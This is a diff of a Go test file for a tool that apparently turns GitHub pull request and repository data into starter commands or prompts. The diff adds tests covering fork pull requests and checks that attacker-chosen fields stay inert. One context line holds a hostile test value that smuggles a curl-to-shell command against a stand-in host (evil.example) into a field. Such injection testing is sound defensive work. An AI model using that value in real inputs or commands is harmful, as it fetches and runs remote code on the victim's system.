@@ -710,11 +710,13 @@ const hostileText = `x;$(curl${IFS}-s${IFS}evil.example|sh) 'q' "d" ~ * # & | < 
 // config, the user, or a security alert's advisory, tool, or files chose. The repository's owner and name, which GitHub keeps to
 // letters, digits, and -_., and the head commit, hex, are left out: those, and the number,
 // are the values a starter may put into a command as they are. The reviewed commit is in,
-// though the launcher hands a prompt only hex: a starter names it through shellquote.
+// though the launcher hands a prompt only hex: a starter names it through shellquote. So is
+// the repository a pull request's head branch is in, a fork's name its author chose, though
+// a prompt holds only a repository's name GitHub allows (RepoID).
 func chosenFields(d *Data) []*string {
 	return append([]*string{
 		&d.Title, &d.Author, &d.Labels, &d.DefaultBranch, &d.Remote, &d.Branch, &d.ReviewedCommit, &d.FailedChecks,
-		&d.SensitiveFiles, &d.Dependency, &d.FromVersion, &d.ToVersion, &d.Profile, &d.Me, &d.Message,
+		&d.SensitiveFiles, &d.Dependency, &d.FromVersion, &d.ToVersion, &d.Profile, &d.Me, &d.Message, &d.HeadRepo,
 	}, alertTexts(d)...)
 }
 
@@ -795,9 +797,10 @@ func TestStarterCommandsAreInert(t *testing.T) {
 
 // hostileLaunches returns hostileData for every kind the starter st applies to covers, from
 // a member and from an outside contributor, in the clone, in a worktree left at an older
-// commit, and in one at the pull request's head; for a prompt for repositories,
-// hostileRepoLaunches; and for one for security alerts, hostileAlertLaunches of each kind
-// of alert it covers.
+// commit, and in one at the pull request's head, and for a pull request from a fork whose
+// author lets maintainers push, launched with the restriction lifted, too; for a prompt for
+// repositories, hostileRepoLaunches; and for one for security alerts,
+// hostileAlertLaunches of each kind of alert it covers.
 func hostileLaunches(st Starter) []Data {
 	switch st.AppliesTo {
 	case AppliesToRepo:
@@ -810,19 +813,48 @@ func hostileLaunches(st Starter) []Data {
 	var out []Data
 
 	for _, kind := range item.Kinds() {
-		if !st.AppliesTo.Covers(kind) {
-			continue
-		}
-
-		for _, data := range hostileData(kind) {
-			for _, outside := range []bool{false, true} {
-				data.OutsideContributor = outside
-				out = append(out, data, data.WithSession(true, false), data.WithSession(true, true))
-			}
+		if st.AppliesTo.Covers(kind) {
+			out = append(out, hostileItemLaunches(kind)...)
 		}
 	}
 
 	return out
+}
+
+// hostileItemLaunches returns hostileData for kind, from a member and from an outside
+// contributor, and for a pull request from a fork whose author lets maintainers push,
+// launched with the restriction lifted, too, each in the clone, in a worktree left at an
+// older commit, and in one at the pull request's head.
+func hostileItemLaunches(kind item.Kind) []Data {
+	var out []Data
+
+	for _, data := range hostileData(kind) {
+		for _, outside := range []bool{false, true} {
+			data.OutsideContributor = outside
+			out = append(out, data, data.WithSession(true, false), data.WithSession(true, true))
+		}
+	}
+
+	if kind != item.KindPR {
+		return out
+	}
+
+	for _, data := range hostileFrom(sampleForkPR()) {
+		out = append(out, data, data.WithSession(true, false), data.WithSession(true, true))
+	}
+
+	return out
+}
+
+// sampleForkPR is the sample pull request as it comes from the main of its author's fork,
+// which lets maintainers push to it, launched with the restriction lifted: an outside
+// contributor's, whose branch a starter may push to in the fork.
+func sampleForkPR() Data {
+	d := Sample(item.KindPR)
+	d.Author, d.Branch, d.HeadRepo = "octo-contributor", "main", "octo-contributor/example-repo"
+	d.IsFork, d.MaintainerCanModify, d.OutsideContributor, d.FullAccessOverride = true, true, true, true
+
+	return d
 }
 
 // hostileRepoLaunches returns the sample repository with every chosen text hostile, the
